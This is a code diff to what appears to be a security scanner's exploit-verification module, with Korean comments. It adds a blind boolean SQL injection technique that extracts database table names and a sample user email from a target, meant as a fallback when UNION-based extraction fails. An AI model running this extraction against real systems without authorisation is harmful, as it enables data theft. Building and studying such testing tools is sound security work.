@@ -15,7 +15,8 @@ from typing import Any, Callable
 
 from ..core.finding import VULN_SQLI, Finding
 from ..verify.exploit import (
-    UnionExploitBuilder, attach_auth_bypass, detect_db_engine,
+    BlindBooleanExtractor, UnionExploitBuilder, attach_auth_bypass,
+    detect_db_engine,
 )
 
 
@@ -109,6 +110,39 @@ def _uniondump_attempt(f: Finding, session=None, delay: float = 0.0) -> Techniqu
     return TechniqueResult("union_dump", False, "체인 추출 실패")
 
 
+def _blind_applies(f: Finding) -> bool:
+    # 블라인드(불리언)는 '응답 반영·에러 노출이 없어도' 통한다 — UNION 의 두 전제가
+    # 깨지는 하드닝 타깃용 폴백. 추출기는 쿼리 파라미터만 지원, 로그인류는 제외.
+    return (f.vuln_type == VULN_SQLI
+            and f.location.get("kind", "query") == "query"
+            and not _is_login(f))
+
+
+def _blind_attempt(f: Finding, session=None, delay: float = 0.0) -> TechniqueResult:
+    """블라인드(불리언) 추출: 참/거짓 응답 차이만으로 테이블·표본 값을 한 글자씩 뽑는다.
+
+    UNION 이 실패하는 '에러 숨김·결과 미반영' 타깃에서도 통한다(결정론 성공 판정:
+    실제로 글자가 복원돼야 success). SQLite 함수 기준.
+    """
+    from ..detectors.base import InjectionTarget
+    loc = f.location
+    tgt = InjectionTarget(url=loc.get("url", ""), param=loc.get("param", ""),
+                          method=loc.get("method", "GET"), kind="query")
+    bx = BlindBooleanExtractor(delay=delay)
+    tables = bx.extract(
+        session, tgt,
+        "(SELECT group_concat(name) FROM sqlite_master WHERE type='table')")
+    if not tables:
+        return TechniqueResult("blind_boolean", False, "블라인드 오라클 보정/추출 실패")
+    sample = bx.extract(session, tgt, "(SELECT email FROM users LIMIT 1)")
+    poc = {"type": "blind", "method": "boolean", "tables": tables,
+           "sample_user": sample}
+    summ = f"블라인드(불리언)로 테이블 추출: {tables}"
+    if sample:
+        summ += f" · 표본 users.email={sample}"
+    return TechniqueResult("blind_boolean", True, summ, poc)
+
+
 DEFAULT_TECHNIQUES: list[Technique] = [
     Technique("union_dump", VULN_SQLI,
               "UNION 체이닝: 테이블→민감 테이블의 컬럼→표본 행까지 단계적으로 추출",
@@ -119,6 +153,10 @@ DEFAULT_TECHNIQUES: list[Technique] = [
     Technique("union_extract", VULN_SQLI,
               "UNION SELECT 로 컬럼 수 맞춰 시스템 테이블/데이터 추출(응답 반영 필요)",
               _union_applies, _union_attempt),
+    Technique("blind_boolean", VULN_SQLI,
+              "블라인드(불리언): 참/거짓 응답 차이만으로 값 추출 — 에러 숨김·결과 "
+              "미반영 타깃에서도 통하는 폴백(UNION 실패 시)",
+              _blind_applies, _blind_attempt),
 ]
 
 
